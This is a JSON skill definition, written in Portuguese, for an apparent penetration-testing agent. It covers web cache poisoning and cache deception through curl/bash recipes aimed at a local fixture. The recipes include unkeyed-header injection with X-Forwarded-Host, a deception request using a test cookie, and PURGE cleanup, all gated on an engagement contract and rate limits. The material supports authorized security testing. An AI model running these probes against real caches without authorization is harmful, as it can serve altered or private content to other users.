@@ -1,0 +1,143 @@
+{
+  "skill": "cache-poisoning",
+  "group": "operations",
+  "routed_by": "signal",
+  "signals": [
+    "cache-compartilhado",
+    "cabecalho-refletido-cacheavel"
+  ],
+  "tier": "padrao",
+  "phase": "exploracao",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "sempre; antes de qualquer pedido com cabeçalho, parâmetro ou cookie fora do normal; lista de candidatos exige também fuzzing",
+      "on_missing": "Pare: volte a `engagement-recon`. \"Exploração\" genérica não cobre esta técnica"
+    },
+    {
+      "contract_field": "Limite de taxa",
+      "applies_when": "sempre; pedidos em série, um por chamada",
+      "on_missing": "Pare: volte a `engagement-recon`"
+    },
+    {
+      "contract_field": "Contato de deconfliction",
+      "applies_when": "Para sinal de terceiro e as Condições de parada (passo 10)",
+      "on_missing": "Registre a lacuna e fique nos passos 2 a 4, sem pedido com cabeçalho, parâmetro ou cookie fora do normal"
+    },
+    {
+      "contract_field": "Dados e credenciais",
+      "applies_when": "Para cache deception com a conta de teste designada (passo 7)",
+      "on_missing": "Não teste deception; registre a lacuna"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para chave de página real ou limpeza por provedor (buster fora da chave)",
+      "on_missing": "Não execute. Fica `suspeita` ou `em validação`; sem limpeza o inverso é esperar o TTL"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "Identificar o cache",
+      "when": "Passo 2; ler Cache-Control, Vary, Age, indicador e Via",
+      "cmd": "# Dois GET à rota própria, com buster novo cada um. -D - mostra cabeçalhos; -m 10 limita cada pedido.\ncurl -sS -m 10 -D - -o /dev/null \"http://127.0.0.1:18080/rota-propria?cb=id-$RANDOM\"\ncurl -sS -m 10 -D - -o /dev/null \"http://127.0.0.1:18080/rota-propria?cb=id-$RANDOM\"",
+      "rate_param": "manual: em série (Limite de taxa)",
+      "produces": "Política de cache e indicador de acerto"
+    },
+    {
+      "name": "Provar o buster na chave (script)",
+      "when": "Passo 3",
+      "cmd": "#!/usr/bin/env bash\n# Prova que o buster entra na chave de cache. Uma execução = 3 pedidos, sem laço.\n# Saídas: 0 buster na chave; 2 sem cache (descartada); 3 buster fora da chave (PARE); 4 curl falhou ou sem indicador (inconclusiva).\nset -u\nBASE=${1:?base, ex.: http://127.0.0.1:18080}\nIND=${2:?cabeçalho que indica acerto, ex.: X-Cache ou CF-Cache-Status}\nM=\"chave-$(date +%s)-$RANDOM\"\nestado() {\n  local cab\n  cab=$(curl -sS -m 10 -D - -o /dev/null \"$1\") || { echo \"VEREDITO: curl falhou em $1; inconclusiva\" >&2; exit 4; }\n  printf '%s\\n' \"$cab\" | tr -d '\\r' | grep -i \"^$IND:\" | head -n 1\n}\na1=$(estado \"$BASE/rota-propria?cb=$M-a\") || exit 4; echo \"A primeira : $a1\"\na2=$(estado \"$BASE/rota-propria?cb=$M-a\") || exit 4; echo \"A repetida : $a2\"\nb1=$(estado \"$BASE/rota-propria?cb=$M-b\") || exit 4; echo \"B primeira : $b1\"\nif [ -z \"$a1\" ] || [ -z \"$a2\" ] || [ -z \"$b1\" ]; then echo \"VEREDITO: sem indicador de acerto em $IND; inconclusiva\"; exit 4; fi\ncase \"$a2\" in *[Hh][Ii][Tt]*) ;; *) echo \"VEREDITO: sem cache nesta rota; descartada\"; exit 2;; esac\ncase \"$b1\" in *[Hh][Ii][Tt]*) echo \"VEREDITO: buster fora da chave; PARE, não envie teste\"; exit 3;; esac\necho \"VEREDITO: buster na chave; prossiga para o teste\"",
+      "rate_param": "3 pedidos por execução, sem laço",
+      "produces": "Veredito: buster na chave / fora da chave / sem cache"
+    },
+    {
+      "name": "Rodar o script da chave",
+      "when": "Passo 3; base e cabeçalho indicador",
+      "cmd": "bash chave.sh http://127.0.0.1:18080 X-Cache",
+      "rate_param": "3 pedidos por execução",
+      "produces": "Veredito da chave para a rota"
+    },
+    {
+      "name": "Cabeçalho não chaveado (script)",
+      "when": "Passo 5; ciclo controle/teste/limpo",
+      "cmd": "#!/usr/bin/env bash\n# Uma execução = dois busters novos = 3 pedidos. Não faz laço.\nset -eu\nBASE=${1:?base, ex.: http://127.0.0.1:18080}\nCAB=${2:?cabeçalho candidato, ex.: X-Forwarded-Host}\nMARCA=\"testador-$(date +%s)-$RANDOM\"\nCTRL=\"$BASE/rota-propria?cb=ctrl-$MARCA\"\nTESTE=\"$BASE/rota-propria?cb=$MARCA\"\necho \"1 controle (sem cabeçalho, buster próprio)\"\ncurl -sS -m 10 -D - \"$CTRL\"; echo\necho \"2 teste (cabeçalho com o marcador, buster novo)\"\ncurl -sS -m 10 -D - -H \"$CAB: $MARCA.invalid\" \"$TESTE\"; echo\necho \"3 pedido limpo, mesmo buster do teste\"\ncurl -sS -m 10 -D - \"$TESTE\"; echo\necho \"buster para o inverso: $TESTE\"",
+      "rate_param": "3 pedidos por candidato, um por vez",
+      "produces": "Script do ciclo; imprime o buster do inverso"
+    },
+    {
+      "name": "Rodar o teste de cabeçalho",
+      "when": "Passo 5; um candidato",
+      "cmd": "bash teste.sh http://127.0.0.1:18080 X-Forwarded-Host",
+      "rate_param": "3 pedidos por execução",
+      "produces": "Resposta dos três pedidos e o buster do inverso"
+    },
+    {
+      "name": "Laço de candidatos (teto 10)",
+      "when": "Passos 5-6; até 10 por rota",
+      "cmd": "head -n 10 candidatos.txt | while read -r c; do echo \"### $c\"; bash teste.sh http://127.0.0.1:18080 \"$c\"; sleep 1; done",
+      "rate_param": "sleep 1 entre candidatos (Limite de taxa)",
+      "produces": "Ciclo por candidato, em série"
+    },
+    {
+      "name": "Cache deception com conta de teste",
+      "when": "Passo 7; conta de teste designada",
+      "cmd": "D=\"http://127.0.0.1:18080/conta/perfil.css?cb=dec-$RANDOM\"\ncurl -sS -m 10 -D - -H 'Cookie: sess=teste' \"$D\"\ncurl -sS -m 10 -D - \"$D\"",
+      "rate_param": "manual: dois pedidos (Limite de taxa)",
+      "produces": "Dado da conta no pedido sem cookie, se deception"
+    },
+    {
+      "name": "Inverso: limpeza por PURGE",
+      "when": "Passo 9; item nominal de limpeza por provedor",
+      "cmd": "# Gate: passo 9 do corpo (item nominal em \"Persistência e modificações\" para limpeza por provedor).\n# Rodou só contra o fixture local, que aceita PURGE do caminho exato (buster impresso pelo teste).\ncurl -sS -m 10 -o /dev/null -w '%{http_code}\\n' -X PURGE \"http://127.0.0.1:18080/rota-propria?cb=<buster-do-teste>\"\ncurl -sS -m 10 -D - -o /dev/null \"http://127.0.0.1:18080/rota-propria?cb=<buster-do-teste>\"",
+      "rate_param": "manual: dois pedidos",
+      "produces": "Código do PURGE e pedido limpo confirmando a remoção"
+    }
+  ],
+  "finding": {
+    "emits": true,
+    "reviewer_requires": "Resposta envenenada servida a um segundo pedido limpo com o mesmo buster: marcador do testador no corpo do pedido limpo, acerto nos cabeçalhos de cache e um controle de outro buster sem o marcador; os três pedidos/respostas no log.md. O inverso (limpeza do buster, conferida) faz parte da prova; sem ele fica `em validação`. Chave real sem item nominal invalida o achado. Falso positivo: marcador refletido só no próprio teste, acerto de outra rodada, buster fora da chave, Vary que separa variantes, página já pública. Sem buster exato, TTL e cabeçalhos de cache, inconclusiva."
+  },
+  "exit": "Cache, TTL observado e a prova do buster na chave no log.md; cada técnica aplicável com veredito, estado, buster, marcador e os três pedidos (não aplicável diz por quê); todo buster que armazenou removido (ou o TTL passou) e conferido; nenhum teste em chave que terceiro pudesse pedir sem item nominal. Pedido parcial: gate, passos 2 a 4, veredito do ramo pedido e o inverso.",
+  "next": [
+    {
+      "when": "A resposta alterada só se obtém por desvio de interpretação entre front e origem",
+      "skill": "request-smuggling"
+    },
+    {
+      "when": "O reflexo não chaveado leva a injeção em parâmetro ou cabeçalho (XSS, redirecionamento)",
+      "skill": "web-exploitation"
+    },
+    {
+      "when": "Deception mostrou dado de conta alcançável por outra conta e a pergunta é o controle de acesso",
+      "skill": "web-api-authorization"
+    },
+    {
+      "when": "Produto e versão do cache identificados",
+      "skill": "cve-watch"
+    },
+    {
+      "when": "Achado confirmado e inverso conferido, ou técnicas descartadas e registradas",
+      "skill": "report-retest"
+    },
+    {
+      "when": "Nada cedeu e não há outro caminho",
+      "skill": "progression"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "O que o revisor exige",
+      "Procedimento: o que decide",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "05c81a891761f70e97b860dff0c1c8fad373d5fb759bb799044ebc54a86b73c8"
+}
